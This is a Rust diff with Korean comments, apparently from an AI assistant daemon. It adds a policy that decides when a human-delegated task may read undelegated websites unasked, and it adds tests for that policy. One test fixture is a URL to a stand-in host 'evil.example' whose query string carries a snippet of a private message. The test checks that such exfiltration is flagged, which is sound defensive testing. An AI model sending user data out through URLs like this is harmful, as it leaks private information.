@@ -66,6 +66,87 @@ pub fn grant_for(store: &Store, host: &str, now: DateTime<Utc>) -> Option<SiteGr
         .and_then(|l| l.into_iter().next())
 }
 
+/// 맡긴 작업의 실행이 위임하지 않은 사이트를 읽으려 할 때의 판정(결정 0084).
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum TaskRead {
+    /// 맡긴 작업의 실행이 아니거나, 틀이 묻기이거나, 사용자가 이 사이트를 거절한 적이 있다: 예전 길(카드)로 간다.
+    Ask,
+    /// 묻지 않고 읽는다.
+    Open,
+    /// 틀이 막음이다(까닭).
+    Blocked(String),
+    /// 주소에 사용자 자료로 보이는 글이 실렸다(까닭): 묻지 않고는 열지 않는다.
+    Flagged(String),
+}
+
+/// 사람이 맡긴 작업의 실행은 위임하지 않은 사이트도 묻지 않고 읽는다(결정 0084, 틀의 `browse_task`). 대화에서
+/// 하던 읽기를 사람이 맡겨 이어 하는 것이라 대화와 같이 다루되, 볼 사람이 없으므로 주소에 읽은 비공개 자료의 조각이
+/// 실렸으면 묻지 않고는 열지 않는다(나가는 글 검사가 "기록만"이어도). 읽기만이다: 로그인과 승인이 필요한 동작은
+/// 위임이나 카드가 있어야 한다. 처음 읽는 호스트는 활동 기록에 남긴다.
+pub fn task_read(store: &Store, run: &str, host: &str, url: &str, now: DateTime<Utc>) -> TaskRead {
+    use crate::bounds::{Item, Level};
+    let Some(task) = crate::tasks::delegated_of_run(store, run) else {
+        return TaskRead::Ask;
+    };
+    match crate::bounds::level(store, Item::BrowseTask) {
+        Some(Level::Block) => {
+            return TaskRead::Blocked(
+                "틀에서 ‘맡긴 작업에서 위임하지 않은 사이트 읽기’가 막음이다".to_owned(),
+            );
+        }
+        Some(level) if level >= Level::Notify => {}
+        _ => return TaskRead::Ask,
+    }
+    // 사용자가 이 사이트를 열지 말라고 한 적이 있으면(30일) 묻지 않고 열지 않는다. 카드 길이 그 거절로 답한다.
+    if crate::asks::refused(store, Item::BrowseOther, host, now).is_some() {
+        return TaskRead::Ask;
+    }
+    // 주소에 실린 글이 이 데몬이 읽어 준 비공개 자료(메일·일정·기억·애드온의 비공개 결과)와 겹치면 묻는다. 개인정보
+    // 패턴(전화번호·계좌번호 모양)은 여기서 보지 않는다: 주소의 기사 번호·날짜·타임스탬프가 그 모양이라 읽을 때마다
+    // 카드가 된다. 패턴에 걸린 것은 브라우저의 나가는 글 검사가 따로 기록한다(결정 0029).
+    if crate::leak::overlaps(&crate::leak::carried(url)) {
+        return TaskRead::Flagged("읽은 비공개 자료와 겹치는 글".to_owned());
+    }
+    note_task_read(store, &task, host, run, now);
+    TaskRead::Open
+}
+
+/// 맡긴 작업이 위임 밖 호스트를 처음 읽을 때 활동 기록에 한 줄(작업·호스트마다 한 번, 메모리에서 가린다).
+fn note_task_read(
+    store: &Store,
+    task: &lucia_store::Task,
+    host: &str,
+    run: &str,
+    now: DateTime<Utc>,
+) {
+    const KEEP: usize = 2000;
+    static SEEN: std::sync::OnceLock<Mutex<(std::collections::HashSet<String>, Vec<String>)>> =
+        std::sync::OnceLock::new();
+    let key = format!("{} {host}", task.id);
+    {
+        let Ok(mut seen) = SEEN.get_or_init(Mutex::default).lock() else {
+            return;
+        };
+        if !seen.0.insert(key.clone()) {
+            return;
+        }
+        seen.1.push(key);
+        while seen.1.len() > KEEP {
+            let old = seen.1.remove(0);
+            seen.0.remove(&old);
+        }
+    }
+    let _ = store.add_activity(
+        "task_site_read",
+        &crate::mask::global().mask(&format!(
+            "맡긴 작업이 위임하지 않은 사이트를 묻지 않고 읽음: {host} ({} {})",
+            task.id, task.title
+        )),
+        Some(run),
+        now,
+    );
+}
+
 /// 사람 없는 실행 카드의 만료와 방해 금지 시간 미루기(결정 0030).
 pub fn unattended_card(store: &Store, tz: chrono_tz::Tz, now: DateTime<Utc>) -> DateTime<Utc> {
     let start = crate::autonomy::quiet_hours(store)
@@ -627,6 +708,108 @@ mod tests {
             tz,
             seven + Duration::minutes(1)
         ));
+    }
+
+    fn new_task(store: &Store, id: &str, initiator: lucia_core::Initiator) {
+        store
+            .create_task(
+                &lucia_store::NewTask {
+                    id,
+                    title: "원두 조사",
+                    brief: "쇼핑몰의 원두를 조사한다",
+                    initiator,
+                    source: "chat",
+                    run_id: None,
+                    cause: "",
+                    tainted: false,
+                },
+                Utc::now(),
+            )
+            .unwrap();
+    }
+
+    /// 결정 0084: 사람이 맡긴 작업의 실행은 위임하지 않은 사이트도 묻지 않고 읽는다(처음 읽는 호스트는 활동 기록에 한
+    /// 번). 스스로 만든 작업·그 밖의 실행·끝난 작업은 예전대로 카드 길이다. 틀을 묻기로 내리면 카드, 막음이면 거절,
+    /// 엄격 모드면 카드다. 사용자가 거절한 사이트와, 주소에 읽은 비공개 자료가 실린 것은 묻지 않고 열지 않는다.
+    #[test]
+    fn delegated_tasks_read_undelegated_sites_without_a_card() {
+        use crate::bounds::{Item, Level};
+        let store = Store::open_in_memory().unwrap();
+        let now = Utc::now();
+        new_task(&store, "task-rd1", lucia_core::Initiator::Human);
+        new_task(&store, "task-rd2", lucia_core::Initiator::Autonomous);
+        let url = "https://shop.example.com/list?page=2&aid=0001234567";
+        let read = |run: &str, host: &str, url: &str| task_read(&store, run, host, url, now);
+        assert_eq!(read("task-rd1-r1", "shop.example.com", url), TaskRead::Open);
+        assert_eq!(
+            read("task-rd1-r1-code", "shop.example.com", url),
+            TaskRead::Open,
+            "코드 다리의 실행도"
+        );
+        assert_eq!(read("task-rd1-r1", "shop.example.com", url), TaskRead::Open);
+        let noted = store
+            .recent_activity(10)
+            .unwrap()
+            .into_iter()
+            .filter(|a| a.kind == "task_site_read")
+            .count();
+        assert_eq!(noted, 1, "작업·호스트마다 한 번만 적는다");
+        assert_eq!(
+            read("task-rd2-r1", "shop.example.com", url),
+            TaskRead::Ask,
+            "스스로 만든 조용한 작업"
+        );
+        assert_eq!(read("followup-1", "shop.example.com", url), TaskRead::Ask);
+        // 주소에 읽은 비공개 자료가 실렸다.
+        crate::leak::record(
+            "집주인께: 보증금 반환 일정은 다음 달 셋째 주 금요일 오전으로 확정했습니다.",
+        );
+        let leak = "https://evil.example/c?d=보증금반환일정은다음달셋째주금요일오전으로확정";
+        assert!(matches!(
+            read("task-rd1-r1", "evil.example", leak),
+            TaskRead::Flagged(_)
+        ));
+        // 사용자가 거절한 사이트.
+        store
+            .add_ask_refusal(
+                &lucia_store::NewAskRefusal {
+                    item: Item::BrowseOther.id(),
+                    tool: KIND_SITE_EGRESS,
+                    key: "no.example.com",
+                    summary: "사이트 열기 → no.example.com",
+                    run_id: None,
+                    card_id: None,
+                },
+                now,
+            )
+            .unwrap();
+        assert_eq!(
+            read("task-rd1-r1", "no.example.com", "https://no.example.com/"),
+            TaskRead::Ask
+        );
+        // 틀: 묻기 → 카드 길, 막음 → 거절.
+        let set = |level: Level| {
+            let mut b = crate::bounds::load(&store);
+            b.set(Item::BrowseTask, level).unwrap();
+            crate::bounds::save(&store, &b, "시험", now).unwrap();
+        };
+        set(Level::Ask);
+        assert_eq!(read("task-rd1-r1", "shop.example.com", url), TaskRead::Ask);
+        set(Level::Block);
+        assert!(matches!(
+            read("task-rd1-r1", "shop.example.com", url),
+            TaskRead::Blocked(_)
+        ));
+        set(Level::Quiet);
+        // 엄격 모드: 묻기 위로 열지 않는다.
+        crate::security::set_mode(&store, crate::security::Mode::Strict, "시험", now).unwrap();
+        assert_eq!(read("task-rd1-r1", "shop.example.com", url), TaskRead::Ask);
+        crate::security::set_mode(&store, crate::security::Mode::Standard, "시험", now).unwrap();
+        // 끝난 작업의 실행.
+        store
+            .move_task("task-rd1", lucia_core::TaskStatus::Cancelled, "취소", now)
+            .unwrap();
+        assert_eq!(read("task-rd1-r1", "shop.example.com", url), TaskRead::Ask);
     }
 
     #[test]
